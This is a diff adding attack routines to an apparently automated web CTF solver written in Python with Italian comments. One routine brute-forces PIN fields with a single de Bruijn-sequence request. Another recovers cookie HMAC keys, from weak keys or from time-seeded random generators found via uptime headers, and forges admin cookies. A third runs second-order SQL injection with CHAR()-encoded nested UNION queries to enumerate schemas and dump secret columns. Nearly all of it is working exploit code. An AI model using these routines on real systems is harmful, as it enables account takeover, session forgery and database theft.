@@ -1733,24 +1733,54 @@ def attack_signed_cookie(start, got):
     return got
 
 
+def _de_bruijn(k, n):
+    """Sequenza di de Bruijn B(k,n): la stringa piu' corta che contiene OGNI combinazione di
+    n simboli su alfabeto di k come SOTTOSTRINGA (algoritmo FKM). La rendo lineare aggiungendo
+    i primi n-1 simboli (copre anche le sequenze a cavallo del wrap). Es. B(10,4) = 10003 char
+    invece dei 40000 della concatenazione di tutti i PIN."""
+    a = [0] * (k * n)
+    seq = []
+
+    def db(t, p):
+        if t > n:
+            if n % p == 0:
+                seq.extend(a[1:p + 1])
+        else:
+            a[t] = a[t - p]
+            db(t + 1, p)
+            for j in range(a[t - p] + 1, k):
+                a[t] = j
+                db(t + 1, t)
+    db(1, 1)
+    s = "".join(str(x) for x in seq)
+    return s + s[:n - 1]
+
+
+_PIN_FIELD = re.compile(r'(?i)(pin|code|codice|otp|passcode|^token$|^secret$)')
+
+
 def attack_pin(start, inv, got):
-    """PIN/codice corto verificato con l'operatore 'in' (sottostringa): invia TUTTI
-    i codici concatenati, cosi' uno qualsiasi combacia. Tipologia: brute-force di un PIN.
-    Scatta solo su form con UN solo campo (testo/numero), come ultima risorsa."""
+    """PIN/codice corto verificato con 'in' (sottostringa) o brute: UNA sola richiesta con la
+    sequenza di de Bruijn che contiene TUTTI i codici di L cifre -> un qualsiasi PIN combacia
+    ('code in pincode'). GENERALE: sceglie i campi dal NOME (pin/code/otp/...) oppure l'unico
+    campo compilabile del form; gli altri campi restano ai loro valori. Tipologia brute-PIN."""
     grab = _grab(got)
+    fillable = ("text", "password", "tel", "number", "search", "hidden", "")
     for f in inv["forms"]:
-        txt = [n for n, ty, _ in f["fields"]
-               if ty in ("text", "password", "tel", "number", "search", "")]
-        if len(txt) != 1:
-            continue
-        n = txt[0]
+        flds = [(n, ty) for n, ty, _ in f["fields"] if n]
+        named = [n for n, ty in flds if _PIN_FIELD.search(n)]
+        one = [n for n, ty in flds if ty in fillable]
+        targets = named or (one if len(one) == 1 else [])   # per-nome, o l'unico campo
         base = {fn: fv for fn, _, fv in f["fields"]}
-        for L in (4, 5):                       # 4 cifre (classico), poi 5
-            allcodes = "".join("%0*d" % (L, i) for i in range(10 ** L))
-            _, hh, bb, _ = _submit(f, dict(base, **{n: allcodes}), f"pin-all {L} cifre")
-            _scan_resp(grab, bb, hh, f"pin-all {L}")
-            if got:
-                return got
+        for n in dict.fromkeys(targets):
+            for L in (4, 5, 6):
+                if 10 ** L > 1_200_000:                     # payload > ~1.2MB: salta
+                    continue
+                seq = _de_bruijn(10, L)
+                _, hh, bb, _ = _submit(f, dict(base, **{n: seq}), f"pin de-bruijn {L} cifre -> {n}")
+                _scan_resp(grab, bb, hh, f"pin {L} -> {n}")
+                if got:
+                    return got
     return got
 
 
@@ -1872,6 +1902,123 @@ def attack_cookie_sqli(start, got):
                 return got
             if budget[0] <= 0:
                 return got
+    return got
+
+
+_HEXTAG = {32: "md5", 40: "sha1", 64: "sha256"}      # lunghezza hex -> algoritmo
+
+
+def _mac(construction, algo, key, msg):
+    """Calcola un tag con la costruzione data. key/msg str o bytes."""
+    f = getattr(hashlib, algo)
+    kb = key.encode() if isinstance(key, str) else key
+    mb = msg.encode() if isinstance(msg, str) else msg
+    if construction == "hmac":
+        return hmac.new(kb, mb, f).hexdigest()
+    if construction == "key+msg":
+        return f(kb + mb).hexdigest()
+    return f(mb + kb).hexdigest()                    # "msg+key"
+
+
+def _rng_key(seed, n, alphabet):
+    random.seed(seed)
+    return "".join(random.choice(alphabet) for _ in range(n))
+
+
+_SEED_FMTS = ("%Y-%m-%d %H:%M:%S", "%Y-%m-%d %H-%M-%S", "%Y-%m-%dT%H:%M:%S",
+              "%Y-%m-%d %H:%M", "%Y/%m/%d %H:%M:%S", "%d/%m/%Y %H:%M:%S")
+_RNG_ALPHABETS = (string.ascii_lowercase, string.ascii_letters,
+                  string.ascii_lowercase + string.digits,
+                  string.ascii_letters + string.digits)
+
+
+def _recover_mac_key(msg, tag, server_now, uptime):
+    """Dato (msg, tag) noto, ritorna (construction, algo, key) che riproduce il tag, o None.
+    Due strade GENERALI: (1) chiave debole/nota (vuota, parole comuni, secret dal sorgente);
+    (2) chiave da RNG di Python seedato sul TEMPO D'AVVIO del processo (classe 'truly random':
+    un header di uptime rivela quando e' partito). Niente valori della singola challenge."""
+    algo = _HEXTAG.get(len(tag))
+    if not algo or not re.fullmatch(r'[0-9a-f]+', tag):
+        return None
+    # (1) chiavi deboli/note + secret raccolti dal sorgente del sito
+    weak = ["", "secret", "key", "password", "changeme", "admin", "supersecret",
+            "secretkey", msg] + list(_SRC_SECRETS)
+    for construction in ("hmac", "key+msg", "msg+key"):
+        for k in dict.fromkeys(weak):
+            if _mac(construction, algo, k, msg) == tag:
+                return (construction, algo, k)
+    # (2) chiave da RNG seedato sul tempo d'avvio (serve una stima dell'avvio)
+    if server_now is None or uptime is None:
+        return None
+    import datetime
+    start = int(server_now) - int(uptime)
+    tries = 0
+    for dsec in range(-10, 11):                       # finestra per skew di clock/latenza
+        for utc in (True, False):
+            base = datetime.datetime.fromtimestamp(
+                start + dsec, datetime.timezone.utc if utc else None)
+            seeds = [base.strftime(f) for f in _SEED_FMTS]
+            seeds += [start + dsec, str(start + dsec)]  # anche seed interi/stringa unix
+            for seed in seeds:
+                for n in (32, 16, 64, 8):
+                    for alpha in _RNG_ALPHABETS:
+                        tries += 1
+                        if tries > 500000:
+                            return None
+                        if _mac("hmac", algo, _rng_key(seed, n, alpha), msg) == tag:
+                            return ("rng:hmac", algo, _rng_key(seed, n, alpha))
+    return None
+
+
+def attack_signed_cookie(start, got):
+    """Cookie firmato: una coppia (messaggio, tag HMAC-hex) nei cookie, es. user=not_admin +
+    signature=<64 hex>. Se la chiave e' debole/nota OPPURE generata da un RNG seedato sul
+    tempo d'avvio (header di uptime -> classe 'truly random'), la si recupera dal (msg,tag)
+    noto e si RI-FIRMA un username elevato (admin/...). Generale, deterministico, no-IA; si
+    auto-disattiva se non c'e' un cookie-tag esadecimale."""
+    grab = _grab(got)
+    st, hh, _, _ = http(start, note="signed-cookie: header (Date/uptime)")
+    hh = hh or {}
+    hlow = {k.lower(): v for k, v in hh.items()}
+    import email.utils, calendar
+    server_now = None
+    if hlow.get("date"):
+        try:
+            server_now = calendar.timegm(email.utils.parsedate(hlow["date"]))
+        except Exception:
+            server_now = None
+    uptime = next((int(re.search(r'\d+', v).group())
+                   for k, v in hlow.items() if "uptime" in k and re.search(r'\d+', v or "")), None)
+
+    cookies = [(c.name, c.value or "") for c in list(_cj)]
+    tags = [(n, v) for n, v in cookies if len(v) in _HEXTAG and re.fullmatch(r'[0-9a-f]+', v)]
+    msgs = [(n, v) for n, v in cookies if (n, v) not in tags and v and len(v) <= 64]
+    for tname, tval in tags:
+        for mname, mval in msgs:
+            rec = _recover_mac_key(mval, tval, server_now, uptime)
+            if not rec:
+                continue
+            construction, algo, key = rec
+            cons = construction.split(":")[-1]
+            print(f"  [+] chiave firma recuperata ({construction}, {algo}) -> ri-firmo da '{mval}'")
+            targets = ["admin", "administrator", "root", "superadmin"]
+            for pre in ("not_", "not-", "non_", "no_", "is_not_"):
+                if mval.lower().startswith(pre):
+                    targets.insert(0, mval[len(pre):])
+            tc = next(c for c in _cj if c.name == tname)
+            mc = next(c for c in _cj if c.name == mname)
+            ot, om = tc.value, mc.value
+            sig_of = {user: _mac(cons, algo, key, user) for user in dict.fromkeys(targets)}
+            for user, usig in sig_of.items():
+                for path in ("admin", "", "index.php", "home.php", "dashboard", "flag"):
+                    mc.value, tc.value = user, usig     # ri-forgia PRIMA di ogni GET: '/' rimanda Set-Cookie not_admin
+                    _, _, bb, _ = http(urllib.parse.urljoin(start, path),
+                                       note=f"signed-cookie {mname}={user} -> {path or '/'}")
+                    grab(bb or "", f"signed-cookie {user}")
+                    if got:
+                        tc.value, mc.value = ot, om
+                        return got
+            tc.value, mc.value = ot, om
     return got
 
 
@@ -2670,6 +2817,62 @@ def attack_sqli_union(start, inv, pages, got):
     return got
 
 
+def attack_sqli_second_order(start, inv, got):
+    """SQLi di SECONDO ORDINE (classe 'inception'): su un parametro numerico una colonna
+    UNION che riflette un literal stringa viene poi RI-USATA come query. Si rileva la
+    colonna riflessa, poi vi si inietta una query interna codificata in CHAR(...) (che
+    aggira anche filtri di keyword/apici), enumerando information_schema e dumpando le
+    colonne flag-like. Generale: nessuna tabella/colonna/flag hardcodata."""
+    grab = _grab(got)
+    budget = [60]
+
+    def charsql(q):
+        return "CHAR(" + ",".join(str(ord(c)) for c in q) + ")"
+
+    for (bu, k), v in list(inv["params"].items()):
+        if not (v or "").strip().lstrip("-").isdigit():   # punto d'iniezione numerico
+            continue
+
+        def shoot(payload):
+            if budget[0] <= 0:
+                return ""
+            budget[0] -= 1
+            _, _, bb, _ = http(bu + "?" + urllib.parse.urlencode({k: payload}),
+                               note="sqli 2nd-order", timeout=8)
+            return bb or ""
+
+        def nest(expr, tail, ncol, col):             # colonna RI-ESEGUITA = query interna in CHAR()
+            cols = ["NULL"] * ncol
+            cols[col] = charsql("0 UNION SELECT %s%s-- " % (expr, (" " + tail) if tail else ""))
+            return "0 UNION SELECT %s-- -" % ",".join(cols)
+
+        # rilevo con un SENTINEL ESEGUITO (0x7a71395a='zq9Z' + version()): se compare, la
+        # query interna gira davvero in quella colonna -> ho ncol e la colonna giusta.
+        found = None
+        for ncol in range(1, 6):
+            for col in range(ncol):
+                if "zq9Z" in shoot(nest("concat(0x7a71395a,version())", "", ncol, col)):
+                    found = (ncol, col)
+                    break
+            if found or budget[0] <= 0:
+                break
+        if not found:
+            continue
+        ncol, col = found
+
+        r = shoot(nest("group_concat(table_name,0x3a,column_name)",
+                       "FROM information_schema.columns WHERE table_schema=database()", ncol, col))
+        pairs = re.findall(r'([A-Za-z0-9_]+):([A-Za-z0-9_]+)', r)
+        pairs.sort(key=lambda tc: 0 if re.search(r'(?i)flag|secret|pass|key', tc[0] + tc[1]) else 1)
+        for tbl, coln in list(dict.fromkeys(pairs))[:8]:
+            grab(shoot(nest(coln, "FROM " + tbl, ncol, col)), f"sqli 2nd-order {tbl}.{coln}")
+            if got:
+                return got
+        if budget[0] <= 0:
+            break
+    return got
+
+
 def _auto_solve(start, inv, pages, got):
     """Lancia gli attacchi per tecnica sull'inventario, si ferma alla prima flag."""
     vprint("-- Attacchi automatici (per tecnica, su tutti gli input) --")
@@ -2692,12 +2895,16 @@ def _auto_solve(start, inv, pages, got):
                       lambda: attack_json_cookie(start, got)),
                      ("SQLi in campo di cookie base64/JSON riflesso (UNION)",
                       lambda: attack_cookie_sqli(start, got)),
+                     ("cookie firmato: chiave debole o RNG seedato sul tempo -> ri-firma admin",
+                      lambda: attack_signed_cookie(start, got)),
                      ("confusione di tipo: password[] / campo[$ne] (NoSQL)",
                       lambda: attack_type_juggle(start, inv, got)),
                      ("SQL injection (login user+pass incluso)",
                       lambda: attack_sqli(start, inv, got)),
                      ("SQLi UNION + bypass blacklist (enumera + estrae)",
                       lambda: attack_sqli_union(start, inv, pages, got)),
+                     ("SQLi di secondo ordine: colonna riflessa ri-eseguita (CHAR nesting)",
+                      lambda: attack_sqli_second_order(start, inv, got)),
                      ("login utente+password (anche registrazione)",
                       lambda: attack_login_flow(start, inv, got)),
                      ("valori forzati dal sorgente (opzioni/switch nascosti)",
